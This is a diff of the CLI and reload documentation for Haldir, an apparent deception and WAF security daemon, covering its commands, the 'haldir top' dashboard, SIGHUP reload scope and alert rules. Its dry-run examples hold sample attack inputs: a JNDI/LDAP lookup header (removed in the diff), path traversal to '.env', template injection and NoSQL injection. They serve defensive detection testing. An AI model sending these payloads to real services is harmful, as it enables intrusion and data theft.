@@ -1,6 +1,6 @@
 ---
 title: CLI, TUI & SIGHUP
-description: 'Every Haldir command: init, run, canaries & canary plant, bans, mouse + keyboard haldir top with v0.2.5 WAF/Landlock/campaign panels, kill-chain reports, flat NDJSON SIEM logging, SIGHUP reload, and secret handling.'
+description: 'Every Haldir command: init, run, update, doctor, status, reload, canaries & canary plant, CIDR bans, mouse + keyboard haldir top with XDP/H3/WS/LLM/WAF/campaign panels, kill-chain reports, flat NDJSON SIEM logging, zero-downtime SIGHUP TLS reload, and secret handling.'
 head:
   - tag: title
     content: 'Haldir CLI, the haldir top dashboard and SIGHUP reload'
@@ -26,11 +26,16 @@ The single `haldir` binary handles initialization, daemon execution, validation,
 | `haldir canary revoke` | `--id <16-hex-id>`, `--config <path>` | Revoke an active canary by its 16-char hex ID |
 | `haldir canary list` | `--config <path>`, `--json` | List all registered canaries (active and revoked) without leaking secrets |
 | `haldir canary plant` | `--config <path>`, `--dir <path>`, `--tetragon-out <path>`, `--force` | Plant symlink-safe `0600` decoy files (`.env.production.bak`, `database.yml`, `id_ed25519_prod.pub`), register 4 canaries in SQLite WAL, and emit a matching Cilium Tetragon `TracingPolicy` YAML |
-| `haldir bans list` | `--config <path>`, `--json` | List active bans from the live daemon (falling back to SQLite WAL) |
-| `haldir unban` / `haldir bans unban` | `<ip>`, `--config <path>`, `--json` | Unban an IP immediately in SQLite WAL and the live daemon `BanTable` |
+| `haldir bans list` | `--config <path>`, `--json` | List active IP, session, and CIDR bans from the live daemon (falling back to SQLite WAL) |
+| `haldir bans ban-cidr` | `<cidr>`, `--ttl-secs 3600`, `--config <path>`, `--json` | Enqueue a durable CIDR prefix ban (`DropCidr`, e.g. `2001:db8::/64`) into SQLite WAL outbox |
+| `haldir unban` / `haldir bans unban` | `<ip-or-cidr>`, `--config <path>`, `--json` | Unban an IP or CIDR prefix immediately in SQLite WAL and the live daemon `BanTable` |
 | `haldir bans dead-letters` | `--config <path>`, `--limit 50`, `--json` | Inspect outbox rows that exhausted retries and entered `dead_letter` |
 | `haldir bans requeue-dead-letters` | `--config <path>` | Requeue all `dead_letter` outbox rows back to `pending` for immediate retry |
-| `haldir check` | `--config <path>`, `--uri <uri>`, `--header "K: V"`, `--ip <ip>`, `--json` | Offline dry-run tester for allowlist, canonicalizer, canaries, and exploit traps |
+| `haldir check` | `--config <path>`, `--method GET`, `--uri <uri>`, `--header "K: V"`, `--body <str>`, `--ip <ip>`, `--json` | Offline dry-run tester for allowlist, canonicalizer, canaries, exploit traps, and Zero-Rule WAF |
+| `haldir update` | `--version latest`, `--check`, `--rollback`, `--offline-dir <dir>`, `--libc auto\|musl\|glibc`, `--restart-systemd`, `--dry-run`, `--force`, `--json` | Self-update from SHA-256 verified GitHub Releases with flat tar guard and atomic `.prev` rollback |
+| `haldir doctor` | `--config <path>`, `--json` | Preflight diagnostics: config, TLS PEM readability, `0600`/symlink key & DB audit, Landlock/BPF kernel, and live daemon probe |
+| `haldir status` | `--config <path>`, `--json` | Concise one-shot summary of daemon health, Landlock, active bans, outbox, and XDP/H3/WS/LLM telemetry |
+| `haldir reload` | `--config <path>`, `--pid <pid>`, `--json` | Pre-validate `haldir.toml` and send zero-downtime `SIGHUP` to the running daemon |
 | `haldir test-alert` | `--config <path>` | Send a synthetic connectivity test to the configured Slack/Discord/OCSF webhook |
 | `haldir emit-bait` | `--format html\|nginx\|caddy\|wordpress\|laravel\|express\|nextjs\|fastapi\|django\|go\|spring\|aspnet\|rails`, `--config <path>`, `--output <path>` | Generate a passive AI-agent canary bait snippet for any backend stack or proxy |
 | `haldir emit-wp-plugin` | `--config <path>`, `--output <path>` | Shorthand alias for `haldir emit-bait --format wordpress` (`haldir-canary-comment.php`) |
@@ -56,17 +61,28 @@ haldir canary revoke --id 0123456789abcdef --config /etc/haldir/haldir.toml
 Inspect live bans, unban false positives without restarting, dry-run detection rules offline, verify alerting sinks, and generate WordPress `mu-plugin` canary traps.
 
 ```bash title="Day-2 operator commands"
-# Live ban inspection (queries /_haldir/admin/bans, falls back to SQLite WAL)
+# Quick status, diagnostics, agile self-update, and validated SIGHUP reload
+haldir status --config /etc/haldir/haldir.toml
+haldir doctor --config /etc/haldir/haldir.toml
+haldir update --check
+sudo haldir update --restart-systemd
+haldir reload --config /etc/haldir/haldir.toml
+
+# Live ban inspection, CIDR prefix bans, and IP/CIDR unban
 haldir bans list --config /etc/haldir/haldir.toml
+haldir bans ban-cidr 2001:db8:abcd::/64 --ttl-secs 3600 --config /etc/haldir/haldir.toml
 haldir unban 203.0.113.42 --config /etc/haldir/haldir.toml
+haldir unban 2001:db8:abcd::/64 --config /etc/haldir/haldir.toml
 
 # Inspect and requeue failed enforcement outbox deliveries
 haldir bans dead-letters --config /etc/haldir/haldir.toml --limit 50
 haldir bans requeue-dead-letters --config /etc/haldir/haldir.toml
 
-# Offline dry-run check against allowlists, path canonicalizer, canaries, and exploit traps
+# Offline dry-run check against allowlists, canonicalizer, canaries, exploit traps, and Zero-Rule WAF
 haldir check --config /etc/haldir/haldir.toml --uri "/%252e%252e/.env"
-haldir check --config /etc/haldir/haldir.toml --uri "/search?q=1" --header 'User-Agent: ${jndi:ldap://192.0.2.1/a}'
+haldir check --config /etc/haldir/haldir.toml --uri "/render?q={{7*7}}"
+haldir check --config /etc/haldir/haldir.toml --method POST --uri "/api/login" \
+  --header "Content-Type: application/json" --body '{"password":{"$ne":null}}'
 
 # Test configured Slack, Discord, or OCSF alert sink (supports *_env and alert_auth_header_env)
 haldir test-alert --config /etc/haldir/haldir.toml
@@ -85,7 +101,7 @@ The control-plane admin listener (`http.admin_listen_addr`, default `127.0.0.1:9
 | `GET /healthz` | Process liveness probe (`200 OK`) for systemd, load balancers, and Kubernetes `livenessProbe` |
 | `GET /readyz` | Readiness probe for `readinessProbe`: answers `200` with `{"status":"ready"}` once the listener is serving; it runs no dependency checks |
 | `GET /_haldir/admin/bans` | JSON list of currently active in-memory bans |
-| `POST /_haldir/admin/unban` | Immediate live unban (`{"ip":"..."}`, signed with `X-Haldir-Signature-256` when `HALDIR_INGEST_SECRET` is set) |
+| `POST /_haldir/admin/unban` | Immediate live unban (`{"ip":"..."}` or `{"cidr":"2001:db8::/64"}`, signed with `X-Haldir-Signature-256` when `HALDIR_INGEST_SECRET` is set) |
 | `GET /_haldir/admin/bait-snippet` | The live web-bait snippet, for proxy header injection or HTML templates |
 
 For Kubernetes DaemonSets running Cilium Tetragon on a local Unix domain socket, point `tetragon.grpc_endpoint` at a `unix://` URI:
@@ -102,7 +118,7 @@ grpc_endpoint = "unix:///var/run/tetragon/tetragon.sock"
 
 Monitor live decisions, active bans, trap counters, and maze hops in a **mouse + keyboard** `ratatui` terminal UI: white and gray, with green, yellow, and red reserved for operational status.
 
-Four tabs: **`1 Overview`** (newest-first live event stream, `TRAPS HIT` KPI card with `z-waf`/`decoy`/`api`/`ssh` counters, plus live **`CAMPAIGNS:`** coordinated kill-chain alert banner whenever multi-layer or cross-IP campaigns are detected), **`2 Active Bans`** (live in-memory RAM sync via `GET /_haldir/admin/bans` with `[LIVE RAM]` badge and SQLite WAL fallback), **`3 Traps & Canaries`** (11 trap surfaces including `Zero-Rule WAF` `SQLi`/`XSS`/`Shell`/`Proto`/`Rate`, `Internal APIs`, `Decoy TCP` `Redis`/`MySQL`/`ES`, `SSH Lateral / Campaigns`, `Kernel Sandbox` `Landlock: ENFORCED`, Cilium Tetragon counters, per-signature SIMD exploit traps, and Enforcer OK/Err breakdown), and **`4 Live Maze`**. `haldir top --once` also outputs dedicated `DECEPTION` and `SANDBOX/KC` (`landlock=... campaigns=...`) summary rows.
+Four tabs: **`1 Overview`** (newest-first live event stream, `TRAPS HIT` KPI card with `z-waf`/`decoy`/`api`/`ssh` counters, plus live **`CAMPAIGNS:`** coordinated kill-chain alert banner whenever multi-layer or cross-IP campaigns are detected), **`2 Active Bans`** (live in-memory RAM sync via `GET /_haldir/admin/bans` with `[LIVE RAM]` badge, CIDR bans, and SQLite WAL fallback), **`3 Traps & Canaries`** (11 trap surfaces including `Zero-Rule WAF` `SQLi`/`XSS`/`Shell`/`XXE`/`SSTI`/`NoSQLi`/`Proto`/`Rate`, `Internal APIs`, `Decoy TCP` `Redis`/`MySQL`/`ES`/`PG`, `XDP drop/pass (v4/v6)`, `H3 / WS / LLM (H/S)`, `SSH Lateral / Campaigns`, `Kernel Sandbox` `Landlock: ENFORCED`, Cilium Tetragon counters, per-signature SIMD exploit traps, and Enforcer OK/Err breakdown), and **`4 Live Maze`**. `haldir top --once` also outputs `DECEPTION`, `PROTO/XDP`, and `SANDBOX/KC` summary rows.
 
 - **Mouse support:** click tabs, single-click rows, double-click or right-click any row to open the Forensic Kill-Chain Inspector, mouse-wheel scroll, click modal buttons or outside modals to dismiss, and click footer shortcuts directly.
 
@@ -148,26 +164,26 @@ haldir report --sqlite-path /var/lib/haldir/haldir.db --limit 10000 --output ./w
 
 ## Zero-Downtime SIGHUP Reload
 
-Send `SIGHUP` to reload policies, allowlists, SQLite canaries, and maze templates atomically without dropping connections.
+Send `SIGHUP` (or run `haldir reload`) to reload policies, TLS certificates, allowlists, SQLite canaries, and maze templates atomically without dropping connections.
 
 ```bash title="Trigger zero-downtime reload"
+haldir reload --config /etc/haldir/haldir.toml
+# or via systemd / kill:
 sudo systemctl reload haldir
-# or directly:
-kill -HUP "$(pidof haldir)"
 ```
 
 | Scope | Configuration Keys |
 | --- | --- |
-| Hot-reloaded (`ArcSwap`) | `allowlist_cidrs` (HTTP, `BanTable`, firewall, XDP, Cloudflare, CrowdSec), `shadow_mode`, `nat_safe_inline_blocking`, `heuristic_blocking`, `blocked_ai_sink`, `[waf]` (all Zero-Rule WAF toggles, `mode`, `inspect_post_body_bytes`, `rate_limit_rpm`, `exclude_paths`), `http.maze_template`, `http.auto_camouflage`, `http.camouflage_probe_url`, `http.exploit_traps`, `http.inject_web_canaries`, `http.inject_json_canaries`, `http.bait_path_prefix`, `http.allowed_origin`, cached stealth/JSON-LD/SourceMap/MCP web bait, SQLite canaries, `[canary]` keyring & `HALDIR_INGEST_SECRET`, `[classifier]` |
-| Restart required | `mode`, `http.enabled`, `http.listen_addr`, `http.admin_listen_addr`, `http.check_listen_addr`, `http.upstream_url`, `http.proxy_protocol_v2`, `http.tls_cert_path`/`tls_key_path`, `http.inline_proxy_permits`, `http.tarpit_permits`, `[ssh]`, `[decoy_services]`, `[router]`, `[storage]`, `[llm]`, `[enforce]`, `[tetragon]`, `[observability]` |
+| Hot-reloaded (`ArcSwap`) | `allowlist_cidrs` (HTTP, SSH, Tetragon, Decoy, `BanTable`, firewall, XDP, Cloudflare, CrowdSec), `shadow_mode` (all subsystems), `trusted_proxies` (HTTP & SSH), `nat_safe_inline_blocking`, `heuristic_blocking`, `blocked_ai_sink`, **TLS certificates** (`http.tls_cert_path`/`tls_key_path` swapped live on TCP `TlsAcceptor` and QUIC/HTTP/3 `Endpoint`), `[waf]` (all Zero-Rule WAF toggles including XXE/SSTI/NoSQLi/multipart, `mode`, `inspect_post_body_bytes`, `rate_limit_rpm`, `exclude_paths`), `http.maze_template`, `http.auto_camouflage`, `http.camouflage_probe_url`, `http.exploit_traps`, `http.inject_web_canaries`, `http.inject_json_canaries`, `http.bait_path_prefix`, `http.allowed_origin`, `http.enable_websocket`, SSH auth policy (`accepted_credentials`, `allow_any_publickey`, `reject_first_n_auth_attempts`), cached stealth/JSON-LD/SourceMap/MCP web bait, SQLite canaries, `[canary]` keyring & `HALDIR_INGEST_SECRET`, `[classifier]` |
+| Restart required | `mode`, `http.enabled`, `http.listen_addr`, `http.admin_listen_addr`, `http.check_listen_addr`, `http.upstream_url`, `http.proxy_protocol_v2`, `http.enable_http2`, `http.enable_http3`, `http.http3_listen_addr`, `http.inline_proxy_permits`, `http.tarpit_permits`, structural `[ssh]`/`[decoy_services]`/`[tetragon]` bind settings, `[router]`, `[storage]`, `[llm]`, `[enforce]`, `[observability]` |
 
-A reload updates HTTP/forward-auth surfaces, `[waf]`, the lock-free `BanTable`, and allowlist CIDRs across firewall, Linux XDP (`ALLOWLIST_V4`/`ALLOWLIST_V6` reconciliation), Cloudflare, and CrowdSec enforcers (`Enforcer::replace_allowlist`). When enabled, the SSH honeypot and Tetragon keep their startup `allowlist_cidrs`/`shadow_mode` until a restart.
+A reload updates HTTP/forward-auth surfaces, TLS certs (TCP + QUIC), `[waf]`, SSH, Tetragon, Decoy services, the lock-free `BanTable`, and allowlist CIDRs across firewall, Linux XDP (`ALLOWLIST_V4`/`ALLOWLIST_V6` reconciliation), Cloudflare, and CrowdSec enforcers (`Enforcer::replace_allowlist`).
 
 <Aside type="note" title="Fail-Closed Reload Validation">
-  Invalid TOML or unreadable secrets abort the reload, keep the running config active, and increment `haldir_config_reload_failed_total`. Successful reloads increment `haldir_config_reloads_total`.
+  Invalid TOML, corrupt TLS PEM files, or unreadable secrets abort the reload before mutating any subsystem, keep the running config and active certificates untouched, and increment `haldir_config_reload_failed_total`. Successful reloads increment `haldir_config_reloads_total`.
 </Aside>
 
-Ship `deploy/observability/prometheus-alerts.yml` to monitor runtime health and burst traps:
+Ship `deploy/observability/prometheus-alerts.yml` to monitor runtime health, kernel confinement, reloads, and attack bursts:
 
 | Alert Name | Trigger Expression | For | Severity |
 | --- | --- | --- | --- |
@@ -176,6 +192,12 @@ Ship `deploy/observability/prometheus-alerts.yml` to monitor runtime health and 
 | `HaldirTarpitBulkheadShedding` | `increase(haldir_tarpit_shed_total[5m]) > 50` | `2m` | `warning` |
 | `HaldirPersistBackpressure` | `increase(haldir_persist_dropped_total[5m]) > 0` | `1m` | `warning` |
 | `HaldirWafOrExploitTrapBurst` | `(sum(increase(haldir_waf_bridge_alerts_total[5m])) or vector(0)) + (sum(increase(haldir_exploit_traps_total[5m])) or vector(0)) > 10` | `1m` | `warning` |
+| `HaldirLandlockDisabled` | `haldir_landlock_enforced == 0` | `5m` | `warning` |
+| `HaldirConfigReloadFailed` | `increase(haldir_config_reload_failed_total[5m]) > 0` | `0m` | `warning` |
+| `HaldirOutboxDeadLetters` | `increase(haldir_outbox_dead_letter_total[5m]) > 0` | `1m` | `critical` |
+| `HaldirZeroRuleWafBurst` | `sum(increase(haldir_waf_detections_total[5m])) > 25` | `1m` | `warning` |
+| `HaldirLateralOrDecoyActivity` | `ssh_lateral + decoy_service + internal_api_decoys > 0` | `0m` | `critical` |
+| `HaldirXdpDropSurge` | `sum(increase(haldir_xdp_packets_total{action="drop"}[5m])) > 1000` | `1m` | `warning` |
 
 <span id="secrets" />
 
